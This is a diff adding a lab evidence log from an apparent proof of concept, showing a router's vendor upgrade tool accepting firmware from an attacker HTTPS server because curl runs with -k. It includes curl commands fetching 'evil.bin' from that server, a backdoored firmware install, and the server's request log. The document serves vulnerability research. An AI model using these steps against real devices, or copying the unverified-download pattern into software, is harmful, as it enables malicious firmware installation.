@@ -1,0 +1,52 @@
+[guest ttyAMA1] run 2026-12-29T01:51:31+0800 start
+### C. download channel: attacker HTTPS server with an untrusted (self-signed) certificate
+$ curl --connect-timeout 4 -o /dev/null https://10.0.2.2:8443/evil.bin   # certificate verification ON
+curl: (60) Cert verify failed: BADCERT_CN_MISMATCH
+
+rc=60
+$ curl -k --connect-timeout 4 -o /dev/null https://10.0.2.2:8443/evil.bin   # vendor flag (-k, firmware.lua:22)
+rc=0
+[... curl help-text lines omitted ...]
+### D. vendor CLI upgrade against the attacker URL: wlc_upgrade https://10.0.2.2:8443/evil.bin
+[lab] invoking vendor wlc_upgrade (unmodified): download -> check -> store -> install
+Downloading...
+[... curl progress-bar line omitted ...]
+Check firmware...
+Init firmware...
+Model: SNR-AP622-I
+Version: 9.9.9
+Revision: 9.9.9-poc-backdoored
+Upload time: 28-12-2026 20:53:16
+Size: 14.9 MB
+Store firmware...
+[... pipe_progress output line "." omitted ...]
+Install firmware...
+Cannot save config while running from ramdisk.
+Performing system upgrade...
+Command failed: Connection failed
+Success
+
+[guest console ttyAMA0 (/dev/console), written by the vendor upgrader in the same run] console_ttyAMA0.log
+Sending TERM to remaining processes ... logd rpcd netifd odhcpd crond umdns ubusd dnsmasq dnsmasq led_control task sh hq grunt uwsgi klishd
+klishd-listen: Stop daemon
+Sending KILL to remaining processes ...
+[... lines with "grep: /proc/mtd" omitted ...]
+[... lines with "Cannot access MTD device" omitted ...]
+[... lines with "grep: /proc/mtd" omitted ...]
+cannot find ubi mtd partition rootfs
+[... lines with "grep: /proc/mtd" omitted ...]
+ubiupdatevol: error!: UBI is not present in the system
+Segmentation fault
+tar: write error: Broken pipe
+ubiupdatevol: error!: UBI is not present in the system
+Segmentation fault
+tar: write error: Broken pipe
+sysupgrade successful
+umount: can't unmount /dev: Device or resource busy
+umount: can't unmount /tmp: Device or resource busy
+umount: can't unmount /: Invalid argument
+[  118.426302] reboot: Restarting system
+
+[host, fake update server in the same network namespace] poc/emu/evidence/attacker_https.log
+01:53:12 client=127.0.0.1 "GET /evil.bin HTTP/1.1" 200 -
+01:53:14 client=127.0.0.1 "GET /evil.bin HTTP/1.1" 200 -
